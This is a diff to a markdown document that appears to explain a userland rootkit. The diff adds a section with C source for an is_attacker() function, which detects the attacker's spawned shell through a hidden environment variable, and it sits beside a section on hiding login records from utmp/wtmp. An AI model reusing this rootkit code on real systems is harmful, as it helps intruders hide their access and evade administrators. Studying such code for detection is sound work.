@@ -60,6 +60,33 @@ static void     init_hidden_literals(void) {
     }
 }
 ```
+### is_attacker
+A check for a special environment variable that should be set in the process.
+```
+/** is_attacker() checks if the process is called by the attacker,
+ * using a special environment variable that is defined in our
+ * spawned shell.
+ */
+
+int is_attacker(void) {
+    init();
+    DEBUG(D_INFO, "called is_attacker()");
+    static int attacker = -1;
+
+    if (attacker != -1)
+        return (attacker);
+
+    if (getenv(HIDDEN_ENV_VAR)) {
+        DEBUG(D_INFO, "This is the attacker.");
+        attacker = 1;
+    }
+    else {
+        DEBUG(D_INFO, "This isn't the attacker.");
+        attacker = 0;
+    }
+    return (attacker);
+}
+```
 ### utmp/wtmp
 Hiding login records from utmp/wtmp is achieved with this code: 
 ```
